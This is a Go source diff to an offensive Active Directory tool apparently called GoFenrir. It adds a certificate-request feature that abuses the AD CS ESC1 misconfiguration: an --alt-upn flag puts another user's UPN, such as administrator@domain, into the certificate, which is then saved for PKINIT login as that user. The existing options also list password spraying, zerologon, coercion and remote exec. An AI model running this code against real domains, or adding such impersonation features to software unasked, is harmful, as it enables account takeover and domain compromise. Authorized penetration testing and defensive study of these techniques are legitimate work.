@@ -11,6 +11,7 @@ import (
 
 	"github.com/0xbbuddha/GoFenrir/core"
 	"github.com/0xbbuddha/GoFenrir/core/db"
+	smbadcs "github.com/0xbbuddha/GoFenrir/modules/smb/adcs"
 	smbcoerce "github.com/0xbbuddha/GoFenrir/modules/smb/coerce"
 	smbcreds "github.com/0xbbuddha/GoFenrir/modules/smb/credentials"
 	smbenum "github.com/0xbbuddha/GoFenrir/modules/smb/enumeration"
@@ -68,6 +69,10 @@ var (
 	smbOneline           bool
 	smbListModules       bool
 	smbModules           []string
+	smbReqCert           bool
+	smbCA                string
+	smbCertTemplate      string
+	smbAltUPN            string
 )
 
 // flag renders a security fact: the insecure state in red, the safe state in green.
@@ -636,6 +641,38 @@ func runSMB(cmd *cobra.Command, args []string) {
 			}
 		}
 
+		if smbReqCert {
+			cn := job.Cred.Username
+			base := cn
+			if smbAltUPN != "" {
+				if i := strings.IndexByte(smbAltUPN, '@'); i > 0 {
+					base = smbAltUPN[:i]
+				} else {
+					base = smbAltUPN
+				}
+			}
+			res, err := smbadcs.RequestCert(session, smbCA, smbCertTemplate, cn, smbAltUPN)
+			if err != nil {
+				out.Failure(fmt.Sprintf("[SMB] Request Cert: %s", err.Error()))
+			} else {
+				certPath, keyPath := base+".crt", base+".key"
+				out.Section("Certificate request", 1)
+				out.TreeDetail("CA", smbCA, false)
+				out.TreeDetail("Template", smbCertTemplate, false)
+				if smbAltUPN != "" {
+					out.TreeDetail("Impersonated (SAN)", smbAltUPN, false)
+				}
+				out.TreeDetail("Request ID", fmt.Sprintf("%d", res.RequestID), false)
+				if err := res.WritePEM(certPath, keyPath); err != nil {
+					out.Failure(fmt.Sprintf("[SMB] Request Cert: write: %s", err.Error()))
+				} else {
+					out.TreeDetail("cert", certPath, false)
+					out.TreeDetail("key", keyPath, false)
+					out.TreeDetail("auth with", fmt.Sprintf("gf ldap <dc> -u %s --cert %s --key %s", base, certPath, keyPath), true)
+				}
+			}
+		}
+
 		if smbEnumAV {
 			avs, err := smbenum.DetectAV(session)
 			if err != nil {
@@ -895,6 +932,14 @@ func init() {
 	smbCmd.Flags().IntVar(&smbLockoutThreshold, "lockout-threshold", 0, "Domain lockout threshold: during --password-spray, stop at threshold-1 attempts per user/host to avoid locking accounts (0 = disabled)")
 	for _, f := range []string{"shares", "null-session", "gpp-passwords", "rid-brute", "rid-start", "rid-end", "local-groups", "sessions", "loggedon-users", "who-has-priv", "server-info", "services", "enum-av", "services-filter", "check-autologon", "enum-rpc", "coerce-to", "coerce-method", "zerologon", "lsa-settings", "exec", "exec-method", "no-output", "spider", "spider-filter", "depth", "password-spray", "continue-on-success", "lockout-threshold"} {
 		smbCmd.Flags().SetAnnotation(f, "group", []string{"Enumeration"})
+	}
+
+	smbCmd.Flags().BoolVar(&smbReqCert, "req-cert", false, "Request a certificate from an AD CS CA via MS-ICPR (ESC1 with --alt-upn); writes cert/key for PKINIT")
+	smbCmd.Flags().StringVar(&smbCA, "ca", "", "CA name for --req-cert (e.g. north-WINTERFELL-CA, from the --adcs output)")
+	smbCmd.Flags().StringVar(&smbCertTemplate, "template", "User", "Certificate template for --req-cert")
+	smbCmd.Flags().StringVar(&smbAltUPN, "alt-upn", "", "ESC1: UPN to impersonate in the cert SAN (e.g. administrator@domain)")
+	for _, f := range []string{"req-cert", "ca", "template", "alt-upn"} {
+		smbCmd.Flags().SetAnnotation(f, "group", []string{"ADCS"})
 	}
 
 	rootCmd.AddCommand(smbCmd)
